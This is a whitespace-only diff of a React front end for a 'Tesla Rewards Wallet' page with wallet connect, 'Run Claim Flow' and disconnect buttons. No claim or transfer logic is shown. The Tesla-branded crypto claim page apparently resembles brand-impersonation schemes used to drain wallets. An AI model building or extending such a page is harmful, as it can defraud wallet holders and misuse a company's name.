  const setStatus = (kind, msg) => {
- setStatusKind(kind);
- setStatusMsg(msg);
+  setStatusKind(kind);
+  setStatusMsg(msg);
  };
 
 
@@ -719,123 +719,123 @@ function TeslaClaimApp() {
  // ========================================
 
  return (
- <div
- style={{
- maxWidth: '450px',
- margin: '30px auto',
- padding: '20px',
- fontFamily: 'Arial, sans-serif',
- color: '#222222',
- }}
- >
- <div
- style={{
- padding: '18px',
- border: '1px solid #dddddd',
- borderRadius: '10px',
- background: '#ffffff',
- overflowWrap: 'anywhere',
- }}
- >
- <h3 style={{ marginTop: 0 }}>
- Tesla Rewards Wallet
- </h3>
+  <div
+   style={{
+    maxWidth: '450px',
+    margin: '30px auto',
+    padding: '20px',
+    fontFamily: 'Arial, sans-serif',
+    color: '#222222',
+   }}
+  >
+   <div
+    style={{
+     padding: '18px',
+     border: '1px solid #dddddd',
+     borderRadius: '10px',
+     background: '#ffffff',
+     overflowWrap: 'anywhere',
+    }}
+   >
+    <h3 style={{ marginTop: 0 }}>
+     Tesla Rewards Wallet
+    </h3>
 
- <p>
- <strong>Connection Status:</strong> {appKitStatus}
- </p>
+    <p>
+     <strong>Connection Status:</strong> {appKitStatus}
+    </p>
 
- {isConnected && address ? (
- <>
- <p style={{ color: '#16833c', fontWeight: '600' }}>
- Wallet Connected
- </p>
+    {isConnected && address ? (
+     <>
+      <p style={{ color: '#16833c', fontWeight: '600' }}>
+       Wallet Connected
+      </p>
 
- <p>
- <strong>Address:</strong> {address}
- </p>
+      <p>
+       <strong>Address:</strong> {address}
+      </p>
 
- <p>
- <strong>Short Address:</strong> {shortAddress}
- </p>
+      <p>
+       <strong>Short Address:</strong> {shortAddress}
+      </p>
 
- <p>
- <strong>Network:</strong> {networkName}
- </p>
+      <p>
+       <strong>Network:</strong> {networkName}
+      </p>
 
- <p>
- <strong>Chain ID:</strong> {activeChainId}
- </p>
+      <p>
+       <strong>Chain ID:</strong> {activeChainId}
+      </p>
 
- <p>
- <strong>Wallet:</strong>{' '}
- {connector?.name || 'Connected wallet'}
- </p>
- 
- {statusMsg && (
- <p style={{ color: statusKind === 'error' ? '#dc3545' : '#16833c', fontWeight: '600' }}>
- {statusMsg}
- </p>
- )}
- 
- {statusLink && (
- <a href={`https://etherscan.io/tx/${statusLink}`} target="_blank" rel="noopener noreferrer">
- View Transaction
- </a>
- )}
- </>
- ) : (
- <p style={{ color: '#666666' }}>
- No wallet is currently connected.
- </p>
- )}
- </div>
+      <p>
+       <strong>Wallet:</strong>{' '}
+       {connector?.name || 'Connected wallet'}
+      </p>
+      
+      {statusMsg && (
+       <p style={{ color: statusKind === 'error' ? '#dc3545' : '#16833c', fontWeight: '600' }}>
+        {statusMsg}
+       </p>
+      )}
+      
+      {statusLink && (
+       <a href={`https://etherscan.io/tx/${statusLink}`} target="_blank" rel="noopener noreferrer">
+        View Transaction
+       </a>
+      )}
+     </>
+    ) : (
+     <p style={{ color: '#666666' }}>
+      No wallet is currently connected.
+     </p>
+    )}
+   </div>
 
- {/* ALWAYS AVAILABLE ACCOUNT BUTTON */}
+   {/* ALWAYS AVAILABLE ACCOUNT BUTTON */}
 
- <button
- type="button"
- onClick={handleWalletOpen}
- disabled={opening || claiming}
- style={primaryButtonStyle}
- >
- {opening
- ? 'Opening Wallet...'
- : claimed
- ? 'Claimed ✓'
- : isConnected
- ? 'Run Claim Flow'
- : 'Connect Wallet'}
- </button>
+   <button
+    type="button"
+    onClick={handleWalletOpen}
+    disabled={opening || claiming}
+    style={primaryButtonStyle}
+   >
+    {opening
+     ? 'Opening Wallet...'
+     : claimed
+     ? 'Claimed ✓'
+     : isConnected
+     ? 'Run Claim Flow'
+     : 'Connect Wallet'}
+   </button>
 
- {/* ALWAYS VISIBLE DISCONNECT CONTROL */}
+   {/* ALWAYS VISIBLE DISCONNECT CONTROL */}
 
- <button
- type="button"
- onClick={handleDisconnect}
- disabled={!isConnected || disconnecting}
- style={disconnectButtonStyle}
- >
- {disconnecting
- ? 'Disconnecting...'
- : isConnected
- ? 'Disconnect Wallet'
- : 'No Wallet Connected'}
- </button>
+   <button
+    type="button"
+    onClick={handleDisconnect}
+    disabled={!isConnected || disconnecting}
+    style={disconnectButtonStyle}
+   >
+    {disconnecting
+     ? 'Disconnecting...'
+     : isConnected
+     ? 'Disconnect Wallet'
+     : 'No Wallet Connected'}
+   </button>
 
- {errorMessage && (
- <p
- role="alert"
- style={{
- marginTop: '15px',
- color: '#dc3545',
- overflowWrap: 'anywhere',
- }}
- >
- {errorMessage}
- </p>
- )}
- </div>
+   {errorMessage && (
+    <p
+     role="alert"
+     style={{
+      marginTop: '15px',
+      color: '#dc3545',
+      overflowWrap: 'anywhere',
+     }}
+    >
+     {errorMessage}
+    </p>
+   )}
+  </div>
  );
 }
 
@@ -845,11 +845,11 @@ function TeslaClaimApp() {
 
 function AppWrapper() {
  return (
- <WagmiProvider config={wagmiAdapter.wagmiConfig}>
- <QueryClientProvider client={queryClient}>
- <TeslaClaimApp />
- </QueryClientProvider>
- </WagmiProvider>
+  <WagmiProvider config={wagmiAdapter.wagmiConfig}>
+   <QueryClientProvider client={queryClient}>
+    <TeslaClaimApp />
+   </QueryClientProvider>
+  </WagmiProvider>
  );
 }
 
@@ -861,12 +861,12 @@ const rootElement = document.getElementById('root');
 
 if (!rootElement) {
  throw new Error(
- 'React root not found. Add <div id="root"></div> to index.html.'
+  'React root not found. Add <div id="root"></div> to index.html.'
  );
 }
 
 createRoot(rootElement).render(
  <React.StrictMode>
- <AppWrapper />
+  <AppWrapper />
  </React.StrictMode>
 );
